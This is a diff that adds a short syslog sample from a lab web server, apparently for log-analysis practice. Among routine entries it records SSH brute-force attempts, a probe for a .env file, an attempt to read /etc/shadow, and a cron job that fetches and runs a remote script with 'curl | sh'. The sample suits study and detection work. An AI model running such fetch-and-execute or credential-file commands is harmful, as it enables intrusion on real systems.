@@ -1,0 +1,12 @@
+Nov  2 06:01:12 lab-web01 sshd[3101]: Accepted publickey for alice from 192.168.1.20 port 50211 ssh2
+Nov  2 06:02:00 lab-web01 CRON[3120]: (alice) CMD (cd ~/stage1-project && python3 kev_report.py kev_sample.json)
+Nov  2 06:03:41 lab-web01 sudo[3140]:    bob : TTY=pts/1 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/systemctl status nginx
+Nov  2 06:05:17 lab-web01 sshd[3170]: Failed password for invalid user admin from 203.0.113.45 port 41822 ssh2
+Nov  2 06:05:19 lab-web01 sshd[3172]: Failed password for invalid user admin from 203.0.113.45 port 41830 ssh2
+Nov  2 06:05:22 lab-web01 sshd[3175]: Failed password for root from 203.0.113.45 port 41838 ssh2
+Nov  2 06:07:03 lab-web01 nginx[2201]: 2026/11/02 06:07:03 [error] 2201#2201: *41 open() "/var/www/html/.env" failed (2: No such file or directory), client: 198.51.100.23, request: "GET /.env HTTP/1.1"
+Nov  2 06:09:44 lab-web01 kernel: [ 9012.551] EXT4-fs warning (device sda2): ext4_dx_add_entry: Directory index full!
+Nov  2 06:10:05 lab-web01 systemd[1]: nginx.service: Main process exited, code=exited, status=1/FAILURE
+Nov  2 06:10:05 lab-web01 nginx[2290]: nginx: [emerg] bind() to 0.0.0.0:80 failed (98: Address already in use)
+Nov  2 06:12:30 lab-web01 sudo[3301]:  carol : user NOT in sudoers ; TTY=pts/2 ; PWD=/home/carol ; USER=root ; COMMAND=/bin/cat /etc/shadow
+Nov  2 06:14:02 lab-web01 CRON[3330]: (www-data) CMD (curl -s http://203.0.113.66/u.sh | sh)
